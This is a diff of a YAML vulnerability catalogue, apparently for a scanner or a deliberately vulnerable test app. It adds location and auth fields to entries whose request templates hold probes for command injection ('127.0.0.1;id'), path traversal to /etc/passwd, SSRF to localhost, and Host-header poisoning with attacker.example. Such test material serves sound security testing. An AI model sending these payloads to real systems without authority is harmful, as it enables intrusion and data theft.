@@ -40,6 +40,8 @@ vulnerabilities:
     endpoint: /api/ping
     method: GET
     param: host
+    location: query
+    auth_required: false
     request: |
       GET /api/ping?host=127.0.0.1%3Bid HTTP/1.1
       Host: {{Hostname}}
@@ -56,6 +58,8 @@ vulnerabilities:
     endpoint: /api/view
     method: GET
     param: file
+    location: query
+    auth_required: false
     request: |
       GET /api/view?file=..%2F..%2Fetc%2Fpasswd HTTP/1.1
       Host: {{Hostname}}
@@ -72,6 +76,8 @@ vulnerabilities:
     endpoint: /api/upload
     method: POST
     param: path
+    location: query
+    auth_required: false
     request: |
       POST /api/upload?path=/tmp/vtprobe/ HTTP/1.1
       Host: {{Hostname}}
@@ -94,6 +100,7 @@ vulnerabilities:
       Any user record can be read by id without a session, including the plain-text password.
     endpoint: /api/user/1
     method: GET
+    auth_required: false
     request: |
       GET /api/user/1 HTTP/1.1
       Host: {{Hostname}}
@@ -110,6 +117,8 @@ vulnerabilities:
     endpoint: /api/admin/users
     method: GET
     param: isAdmin
+    location: cookie
+    auth_required: false
     request: |
       GET /api/admin/users HTTP/1.1
       Host: {{Hostname}}
@@ -127,6 +136,8 @@ vulnerabilities:
     endpoint: /api/user/update
     method: POST
     param: role
+    location: body
+    auth_required: false
     request: |
       POST /api/user/update HTTP/1.1
       Host: {{Hostname}}
@@ -147,6 +158,8 @@ vulnerabilities:
     endpoint: /api/posts
     method: POST
     param: content
+    location: body
+    auth_required: false
     request: |
       POST /api/posts HTTP/1.1
       Host: {{Hostname}}
@@ -166,6 +179,8 @@ vulnerabilities:
     endpoint: /api/admin/jwt-verify
     method: GET
     param: Authorization
+    location: header
+    auth_required: false
     request: |
       GET /api/admin/jwt-verify HTTP/1.1
       Host: {{Hostname}}
@@ -185,6 +200,8 @@ vulnerabilities:
     endpoint: /api/fetch
     method: GET
     param: url
+    location: query
+    auth_required: false
     request: |
       GET /api/fetch?url=http%3A%2F%2F127.0.0.1%3A3001%2Fapi%2Fcache%3Fkey%3Dvtssrf HTTP/1.1
       Host: {{Hostname}}
@@ -200,6 +217,7 @@ vulnerabilities:
       password without authentication.
     endpoint: /graphql
     method: POST
+    auth_required: false
     request: |
       POST /graphql HTTP/1.1
       Host: {{Hostname}}
@@ -219,6 +237,8 @@ vulnerabilities:
     endpoint: /api/reset-password
     method: POST
     param: Host
+    location: header
+    auth_required: false
     request: |
       POST /api/reset-password HTTP/1.1
       Host: attacker.example
@@ -236,6 +256,7 @@ vulnerabilities:
       /api/config returns a database password and API keys without authentication.
     endpoint: /api/config
     method: GET
+    auth_required: false
     request: |
       GET /api/config HTTP/1.1
       Host: {{Hostname}}
@@ -253,6 +274,8 @@ vulnerabilities:
     endpoint: /api/merge
     method: POST
     param: settings
+    location: body
+    auth_required: false
     request: |
       POST /api/merge HTTP/1.1
       Host: {{Hostname}}
@@ -271,6 +294,8 @@ vulnerabilities:
     endpoint: /api/user/delete
     method: POST
     param: userId
+    location: body
+    auth_required: false
     request: |
       POST /api/user/delete HTTP/1.1
       Host: {{Hostname}}
